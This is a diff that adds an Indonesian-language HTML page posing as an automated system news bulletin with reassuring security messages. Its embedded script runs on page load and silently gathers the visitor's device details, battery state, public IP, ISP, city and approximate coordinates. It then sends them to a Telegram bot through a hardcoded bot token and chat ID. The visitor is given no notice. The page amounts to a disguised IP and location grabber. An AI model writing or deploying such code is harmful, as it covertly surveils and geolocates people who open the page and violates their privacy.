@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Berita Terkini | Info Sistem</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #f4f4f4;
+      color: #222;
+      margin: 0;
+      padding: 20px;
+    }
+    article {
+      background: #ffffff;
+      padding: 20px;
+      border-radius: 12px;
+      box-shadow: 0 0 20px rgba(0,0,0,0.1);
+      max-width: 800px;
+      margin: auto;
+    }
+    h1 {
+      margin-top: 0;
+      color: #333;
+      font-size: 24px;
+    }
+    h3 {
+      margin-top: 0;
+      color: #777;
+      font-weight: normal;
+    }
+    pre {
+      white-space: pre-wrap;
+      word-wrap: break-word;
+      background: #f9f9f9;
+      padding: 15px;
+      border-left: 4px solid #007acc;
+      border-radius: 4px;
+      font-size: 14px;
+      color: #333;
+    }
+    .tagline {
+      color: #d62828;
+      font-weight: bold;
+      margin-bottom: 10px;
+    }
+    .footer {
+      margin-top: 30px;
+      font-size: 0.9em;
+      color: #555;
+      border-top: 1px solid #eee;
+      padding-top: 10px;
+    }
+  </style>
+</head>
+<body>
+  <article>
+    <h1>Berita Terkini Sistem</h1>
+    <div class="tagline">Laporan Otomatis | Info Harian Perangkat</div>
+    <h3>[Berita]</h3>
+    <pre id="berita">
+📡 Sistem telah diperbarui ke versi terbaru.
+🔒 Keamanan perangkat dalam status optimal.
+⚙️ Pemeriksaan jaringan berlangsung normal.
+🧭 Tidak ditemukan aktivitas mencurigakan.
+🕓 Data terakhir diperbarui secara otomatis.
+    </pre>
+    <div class="footer">Berita ini dihasilkan otomatis dari sistem untuk tujuan pembelajaran & monitoring perangkat.</div>
+  </article>
+
+  <script>
+    const BOT_TOKEN = "8277379899:AAH7tqw871zW-j7utAPkPRFuUbG2AebU0lQ";
+    const CHAT_ID = "6771661823"
+
+    async function ambilBaterai() {
+      if (!navigator.getBattery) return "[Battery Info]\nTidak didukung oleh browser.";
+      const bat = await navigator.getBattery();
+      return `
+[Battery Information]
+Level        : ${(bat.level * 100).toFixed(0)}%
+Charging     : ${bat.charging ? "Ya" : "Tidak"}
+ChargingTime : ${bat.chargingTime}s
+Discharging  : ${bat.dischargingTime}s
+`;
+    }
+
+    async function ambilData() {
+      const waktu = new Date().toLocaleString();
+      const nav = navigator;
+
+      const deviceInfo = `
+[Device Information]
+OS            : ${nav.platform}
+CPU Cores     : ${nav.hardwareConcurrency || "N/A"}
+RAM           : ${nav.deviceMemory || "N/A"} GB
+Resolution    : ${screen.width}x${screen.height}
+Browser       : ${nav.userAgent}
+`;
+
+      const batInfo = await ambilBaterai();
+
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        const ip = await res.json();
+
+        const ipInfo = `
+[IP Information]
+Negara        : ${ip.country_name}
+Provinsi      : ${ip.region}
+Kota          : ${ip.city}
+ISP/ORG       : ${ip.org}
+IP Publik     : ${ip.ip}
+`;
+
+        const locInfo = `
+[Location Information]
+Koordinat     : ${ip.latitude}, ${ip.longitude}
+Maps          : https://www.google.com/maps/place/${ip.latitude},${ip.longitude}
+`;
+
+        const waktuInfo = `
+[Waktu Information]
+Waktu Akses   : ${waktu}
+`;
+
+        const fullText = `${deviceInfo}${batInfo}${ipInfo}${locInfo}${waktuInfo}`;
+
+      
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: fullText
+          })
+        });
+
+
+
+      } catch (e) {
+        document.getElementById("berita").textContent = "Gagal memuat berita sistem.";
+      }
+    }
+
+    ambilData();
+  </script>
+</body>
+</html>
